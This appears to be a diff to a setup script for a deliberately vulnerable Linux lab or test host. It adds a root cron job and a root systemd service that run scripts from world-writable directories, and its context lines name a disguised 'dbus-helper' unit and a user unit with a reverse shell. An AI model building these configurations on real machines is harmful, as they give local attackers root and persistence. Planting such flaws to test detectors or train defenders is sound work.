@@ -104,6 +104,30 @@ WantedBy=multi-user.target
 EOF
 mkdir -p /etc/systemd/system/multi-user.target.wants
 ln -sf /etc/systemd/system/dbus-helper.service /etc/systemd/system/multi-user.target.wants/dbus-helper.service
+# --- writable programs run as root (web shell foothold -> root) ------------------------
+step "root cron job running a script in a world-writable directory"
+mkdir -p /opt/backup
+printf '#!/bin/sh\ntar czf /var/backups/www.tgz /var/www 2>/dev/null\n' >/opt/backup/backup.sh
+chmod 755 /opt/backup/backup.sh
+chmod 777 /opt/backup
+echo "30 2 * * * root /opt/backup/backup.sh" >/etc/cron.d/www-backup
+chmod 644 /etc/cron.d/www-backup
+step "root service whose script a hosting panel made world-writable (chmod -R 777)"
+mkdir -p /var/tmp/springboot/vhost/scripts
+printf '#!/bin/sh\nexec sleep 3600\n' >/var/tmp/springboot/vhost/scripts/x.sh
+chmod -R 777 /var/tmp/springboot
+cat >/etc/systemd/system/spring_x.service <<EOF
+[Unit]
+Description=spring vhost
+
+[Service]
+ExecStart=/bin/bash /var/tmp/springboot/vhost/scripts/x.sh
+Restart=always
+
+[Install]
+WantedBy=multi-user.target
+EOF
+
 step "user unit with a reverse shell"
 mkdir -p /home/guestx/.config/systemd/user/default.target.wants
 cat >/home/guestx/.config/systemd/user/dbus-sync.service <<EOF
